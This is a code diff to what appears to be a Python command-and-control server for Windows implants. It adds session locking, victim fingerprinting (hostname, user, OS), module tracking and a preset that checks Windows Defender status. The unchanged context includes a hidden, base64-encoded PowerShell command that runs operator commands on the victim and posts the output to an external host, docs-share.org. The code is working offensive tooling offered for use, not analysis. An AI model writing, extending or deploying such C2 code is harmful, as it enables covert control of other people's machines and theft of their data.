@@ -31,6 +31,7 @@ PAYLOAD_KEY_FILE = 'key'
 DOMAIN = "192.168.1.66"
 
 SESSIONS = {}
+SESSION_LOCK = threading.Lock()
 SESSION_COUNTER = 1
 CURRENT_SESSION_ID = None
 
@@ -56,6 +57,7 @@ PRESETS = {
     'admins': 'net localgroup administrators',
     'shares': 'net share',
     'arp': 'arp -a',
+    'av': 'sc query Windefend',
 }
 
 def load_modules():
@@ -77,6 +79,12 @@ class Session:
         self.cmd_queue = []
         self.mode = 'raw'
         self.pending_task = None
+        self.fingerprinted = False
+        self.hostname = ''
+        self.user = ''
+        self.os = ''
+        self.loaded_modules = set()
+        self.cmd_capable = False
 
     def checkin(self):
         self.last_checkin = time.time()
@@ -91,24 +99,41 @@ def get_session_by_ip(ip):
 def log(msg):
     console.print(msg)
 
+def _parse_fingerprint(session, output):
+    lines = [l.strip() for l in output.strip().splitlines() if l.strip()]
+    try:
+        for l in lines:
+            if l.startswith('OS Name:'):
+                session.os = l.split(':', 1)[1].strip().replace('Microsoft ', '')
+            elif '\\' in l and not l.startswith('OS'):
+                session.user = l
+            elif not session.hostname and l and not l.startswith('OS') and '\\' not in l and ':' not in l:
+                session.hostname = l
+    except Exception:
+        pass
+
 class C2Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
         if self.path == BEACON_PATH:
             client_ip = self.client_address[0]
-            session = get_session_by_ip(client_ip)
-            
-            if not session:
-                global SESSION_COUNTER
-                session = Session(SESSION_COUNTER, client_ip)
-                SESSIONS[SESSION_COUNTER] = session
-                SESSION_COUNTER += 1
-                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ NEW: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
+            new_session = False
+            with SESSION_LOCK:
+                session = get_session_by_ip(client_ip)
+                if not session:
+                    global SESSION_COUNTER
+                    session = Session(SESSION_COUNTER, client_ip)
+                    SESSIONS[SESSION_COUNTER] = session
+                    SESSION_COUNTER += 1
+                    new_session = True
+            if new_session:
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ {session.id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
             
             session.checkin()
 
             if session.pending_task:
                 name = session.pending_task
                 session.pending_task = None
+                session.loaded_modules.add(name.replace('.bin', ''))
                 log(f"[grey74][♱] Sent: {name}[/grey74]\n")
 
             if session.task_queue:
@@ -221,6 +246,11 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 session = get_session_by_ip(client_ip)
                 if session:
                     session.checkin()
+                    if not session.cmd_capable:
+                        session.cmd_capable = True
+                        session.loaded_modules.add('pipes')
+                    if not session.hostname:
+                        _parse_fingerprint(session, decoded)
                     log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
                 else:
                     log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'════════'*10}[/grey50]\n{decoded}\n[grey50]{'════════'*10}[/grey50]")
@@ -307,12 +337,14 @@ def command_input_thread():
             elif base_cmd == 'mice' or base_cmd == 'sessions':
                 table = Table(border_style="grey35", header_style="grey50")
                 table.add_column("ID", style="red3", justify="center")
-                table.add_column("IP Address", style="grey58")
-                table.add_column("Last Checkin", style="sky_blue2")
-                table.add_column("Mode", style="grey74", justify="center")
+                table.add_column("Host", style="grey58")
+                table.add_column("User", style="grey74")
+                table.add_column("OS", style="grey58")
+                table.add_column("IP", style="grey74")
+                table.add_column("Seen", style="sky_blue2")
                 for s in SESSIONS.values():
                     last_seen = time.time() - s.last_checkin
-                    table.add_row(str(s.id), s.ip, f"{last_seen:.1f}s ago", s.mode)
+                    table.add_row(str(s.id), s.hostname or '-', s.user or '-', s.os or '-', s.ip, f"{last_seen:.0f}s")
                 console.print(table)
                 continue
 
@@ -376,9 +408,12 @@ def command_input_thread():
             session = SESSIONS[CURRENT_SESSION_ID]
 
             if base_cmd in MODULES:
-                mod_path = MODULES[base_cmd]
-                session.task_queue.append(mod_path)
-                console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
+                if base_cmd in session.loaded_modules or (base_cmd == 'pipes' and session.cmd_capable):
+                    console.print(f"[grey50][*] {base_cmd} already loaded[/grey50]")
+                else:
+                    mod_path = MODULES[base_cmd]
+                    session.task_queue.append(mod_path)
+                    console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
                 continue
 
             if base_cmd in PRESETS:
@@ -417,13 +452,13 @@ def command_input_thread():
             else:
                 if session.mode == 'raw':
                     session.cmd_queue.append(cmd)
-                    console.print(f"[𝒊] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued: {cmd}", style="grey58")
                 else:
                     raw_ps = f'[System.Net.ServicePointManager]::Expect100Continue = $false; $o=({cmd} *>&1 | Out-String); if ([string]::IsNullOrEmpty($o)) {{ $o = " " }}; $b=[System.Text.Encoding]::UTF8.GetBytes($o); iwr https://docs-share.org///results -UseBasicParsing -Method POST -Body $b'
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[𝒊] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued: {cmd}", style="grey58")
 
         except EOFError:
             break
